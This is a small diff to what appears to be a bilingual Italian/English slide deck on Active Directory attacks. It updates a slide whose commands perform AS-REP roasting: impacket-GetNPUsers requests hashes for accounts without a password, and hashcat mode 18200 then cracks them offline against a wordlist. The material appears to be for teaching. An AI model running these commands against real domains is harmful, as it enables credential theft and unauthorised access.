@@ -47,7 +47,7 @@ slides:
     title: {it: "Chiedi e cracca", en: "Request and crack"}
     code: |
       # nessuna password: -no-pass
-      GetNPUsers.py example.com/ -no-pass \
+      impacket-GetNPUsers example.com/ -no-pass \
         -usersfile users.txt -dc-ip 192.0.2.10
       # cracca l'AS-REP offline
       hashcat -m 18200 asrep.txt rockyou.txt
